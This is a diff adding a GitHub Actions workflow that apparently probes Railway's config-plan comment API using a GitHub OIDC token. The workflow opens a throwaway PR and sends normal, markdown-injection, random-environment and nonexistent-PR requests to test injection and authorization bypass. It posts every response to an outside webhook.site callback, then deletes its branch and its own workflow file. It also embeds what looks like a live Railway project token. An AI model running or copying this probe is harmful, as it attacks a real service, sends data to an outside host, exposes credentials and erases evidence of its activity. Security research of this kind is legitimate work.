@@ -1,0 +1,62 @@
+name: rl-oidc-fixture-1215b
+
+on:
+  push:
+    branches:
+      - main
+
+permissions:
+  contents: write
+  pull-requests: write
+  id-token: write
+
+jobs:
+  probe:
+    if: github.repository == 'mikoloakmdev01/rl-oidc-fixture-1215b'
+    runs-on: ubuntu-latest
+    env:
+      GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+      RAILWAY_TOKEN: 'rlwy_proj_mbCPpL96Wr3EGGthbTIrTYv45cR3zKc1nG1p9LrD'
+      ENVIRONMENT_ID: '30f9aa6f-fa95-4dfc-8353-4559edc517c1'
+      CALLBACK_URL: 'https://webhook.site/c8456225-8945-4aec-ac9e-dac00b934968'
+    steps:
+      - name: Probe Railway config plan comment mutation
+        shell: bash
+        run: |
+          set -euo pipefail
+          OIDC="$(curl -fsS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=railway" | jq -r .value)"
+          API="https://api.github.com/repos/$GITHUB_REPOSITORY"
+          AUTH="Authorization: Bearer $GITHUB_TOKEN"
+          curl -fsS -X POST -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/git/refs" -d "{\"ref\":\"refs/heads/rl-oidc-pr\",\"sha\":\"$GITHUB_SHA\"}" >/dev/null || true
+          CONTENT="$(printf 'oidc fixture %s\n' "$GITHUB_RUN_ID" | base64 -w0)"
+          curl -fsS -X PUT -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/contents/rl-oidc-pr.txt" -d "{\"message\":\"rl oidc fixture pr\",\"content\":\"$CONTENT\",\"branch\":\"rl-oidc-pr\"}" >/dev/null
+          PR_JSON="$(curl -fsS -X POST -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/pulls" -d '{"title":"RL OIDC fixture PR","head":"rl-oidc-pr","base":"main","body":"fixture"}')"
+          PR="$(echo "$PR_JSON" | jq -r .number)"
+          echo "PR=$PR"
+          call_arm() {
+            local label="$1" plan="$2" pr="$3" env="$4"
+            local payload resp url cid body
+            payload="$(jq -n --arg oidc "$OIDC" --argjson pr "$pr" --arg env "$env" --argjson plan "$plan" '{query:"mutation($input: EnvironmentConfigPlanCommentUpsertInput!) { environmentConfigPlanCommentUpsert(input: $input) { commentId url } }", variables:{input:{environmentId:$env, githubOidcToken:$oidc, prNumber:$pr, plan:$plan}}}')"
+            resp="$(curl -sS -H "project-access-token: $RAILWAY_TOKEN" -H "Content-Type: application/json" -d "$payload" https://backboard.railway.com/graphql/v2 || true)"
+            url="$(echo "$resp" | jq -r '.data.environmentConfigPlanCommentUpsert.url // empty' 2>/dev/null || true)"
+            body=""
+            if [ -n "$url" ]; then
+              cid="$(echo "$url" | sed -n 's/.*issuecomment-\([0-9][0-9]*\).*/\1/p')"
+              if [ -n "$cid" ]; then
+                body="$(curl -sS -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/issues/comments/$cid" | jq -c '{id:.id,body:.body,user:.user.login,url:.html_url}' 2>/dev/null || true)"
+              fi
+            fi
+            jq -n --arg arm "$label" --argjson pr "$pr" --arg resp "$resp" --arg body "$body" '{arm:$arm,pr:$pr,response:$resp,comment:$body}' | curl -fsS -X POST -H "Content-Type: application/json" -d @- "$CALLBACK_URL" >/dev/null || true
+          }
+          NORMAL='{"changes":[{"kind":"~","summary":"rl oidc fixture normal change"}],"destructive":false,"sourceTree":"fixture","configEtag":"etag","changeSetHash":"hash","cliVersion":"5.84.0"}'
+          INJECT='{"changes":[{"kind":"~","summary":"normal }\n</code> **bold** [link](https://example.invalid) @mikoloakmdev01\n### injected heading"}],"destructive":true,"sourceTree":"fixture","configEtag":"etag","changeSetHash":"hash","cliVersion":"5.84.0"}'
+          call_arm normal "$NORMAL" "$PR" "$ENVIRONMENT_ID"
+          call_arm plan-injection "$INJECT" "$PR" "$ENVIRONMENT_ID"
+          call_arm random-env "$NORMAL" "$PR" "00000000-0000-4000-8000-000000000000"
+          call_arm nonexistent-pr "$NORMAL" "999999" "$ENVIRONMENT_ID"
+          curl -sS -X PATCH -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/pulls/$PR" -d '{"state":"closed"}' >/dev/null || true
+          curl -sS -X DELETE -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/git/refs/heads/rl-oidc-pr" >/dev/null || true
+          FILESHA="$(curl -sS -H "$AUTH" "$API/contents/.github/workflows/rl-oidc-fixture.yml" | jq -r .sha // empty)"
+          if [ -n "$FILESHA" ]; then
+            curl -sS -X DELETE -H "$AUTH" -H "Content-Type: application/json" "$API/contents/.github/workflows/rl-oidc-fixture.yml" -d "{\"message\":\"remove temporary rl oidc workflow\",\"sha\":\"$FILESHA\",\"branch\":\"main\"}" >/dev/null || true
+          fi
